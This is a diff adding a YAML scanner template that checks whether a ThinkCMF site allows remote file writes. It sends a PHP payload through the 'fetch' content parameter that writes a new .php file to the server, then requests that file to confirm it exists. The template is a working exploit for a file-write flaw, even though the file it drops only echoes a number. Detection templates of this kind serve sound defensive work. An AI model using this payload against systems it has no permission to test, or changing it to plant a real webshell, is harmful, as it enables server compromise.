@@ -1,0 +1,31 @@
+id: thinkcmf-write-shell
+info:
+    name: thinkcmf-write-shell
+    author: xlens
+    severity: medium
+    reference:
+        - https://www.freebuf.com/vuls/217586.html
+    tags: xlens-seed,thinkcmf-write-shell
+variables:
+    r: '{{rand_int(10000,20000)}}'
+    r1: '{{rand_int(1000000000,2000000000)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/index.php?a=fetch&content=%3C?php+file_put_contents(%22{{r}}.php%22,%22%3C?php+echo+{{r1}}%3B%22)%3B'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - "true"
+    - id: r1
+      method: GET
+      path:
+        - '{{BaseURL}}/{{r}}.php'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - status_code == 200 && contains(body, to_string(to_string(r1)))
+flow: http(0) && http(1)
